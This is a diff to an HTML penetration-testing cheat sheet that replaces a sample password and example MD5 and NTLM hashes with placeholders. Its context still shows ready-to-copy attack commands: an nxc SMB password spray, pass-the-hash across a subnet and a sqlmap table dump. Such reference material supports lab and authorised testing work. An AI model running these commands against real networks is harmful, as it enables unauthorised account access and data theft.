@@ -645,10 +645,10 @@ host target.htb          # A record (IP)</div><div class="cmd-desc">Quick single
   <div class="subsection">
     <div class="subsection-title">Credential Testing & Spraying</div>
     <div class="card-grid">
-      <div class="cmd-card" data-cmd="nxc smb 10.10.10.10 -u users.txt -p 'Password123!' --continue-on-success" data-desc="Password spray against user list">
-        <div class="cmd-card-header"><span class="cmd-label">⭐ Password Spray</span><div class="cmd-actions"><button class="cmd-btn fav-btn" onclick="toggleFav(this)">★</button><button class="cmd-btn" onclick="copyCmd(this,\"nxc smb 10.10.10.10 -u users.txt -p 'Password123!' --continue-on-success\")">copy</button></div></div>
+      <div class="cmd-card" data-cmd="nxc smb 10.10.10.10 -u users.txt -p 'REDACTED_TEST_PASSWORD' --continue-on-success" data-desc="Password spray against user list">
+        <div class="cmd-card-header"><span class="cmd-label">⭐ Password Spray</span><div class="cmd-actions"><button class="cmd-btn fav-btn" onclick="toggleFav(this)">★</button><button class="cmd-btn" onclick="copyCmd(this,\"nxc smb 10.10.10.10 -u users.txt -p 'REDACTED_TEST_PASSWORD' --continue-on-success\")">copy</button></div></div>
         <div class="cmd-body"><div class="cmd-code">nxc smb 10.10.10.10 \
-  -u users.txt -p 'Password123!' \
+  -u users.txt -p 'REDACTED_TEST_PASSWORD' \
   --continue-on-success</div><div class="cmd-desc">One password against many users. ALWAYS check password policy first. <code>[+]</code> = valid, <code>Pwn3d!</code> = admin. Wait 30+ min between sprays.</div></div>
       </div>
       <div class="cmd-card" data-cmd="nxc smb 10.10.10.0/24 -u administrator -H 'aad3b435b51404eeaad3b435b51404ee:ntlmhash' --local-auth" data-desc="Pass-the-hash across network">
@@ -903,9 +903,9 @@ sqlmap -u '...' -D dbname -T users --dump --batch</div><div class="cmd-desc">Pro
     <div class="table-wrap">
       <table class="ref-table">
         <tr><th>-m</th><th>Hash Type</th><th>Example Hash</th></tr>
-        <tr><td>0</td><td>MD5</td><td>d8578edf8458ce06fbc5bb76a58c5ca4</td></tr>
+        <tr><td>0</td><td>MD5</td><td>&lt;SYNTHETIC_MD5_HASH&gt;</td></tr>
         <tr><td>100</td><td>SHA1</td><td>a94a8fe5ccb19ba61c4c0873d391e987...</td></tr>
-        <tr><td>1000</td><td>NTLM</td><td>b4b9b02e6f09a9bd760f388b67351e2b</td></tr>
+        <tr><td>1000</td><td>NTLM</td><td>&lt;SYNTHETIC_NTLM_HASH&gt;</td></tr>
         <tr><td>1800</td><td>sha512crypt ($6$)</td><td>$6$salt$hash...</td></tr>
         <tr><td>3200</td><td>bcrypt ($2*$)</td><td>$2y$10$salt$hash...</td></tr>
         <tr><td>5600</td><td>NetNTLMv2</td><td>user::domain:challenge:hash...</td></tr>
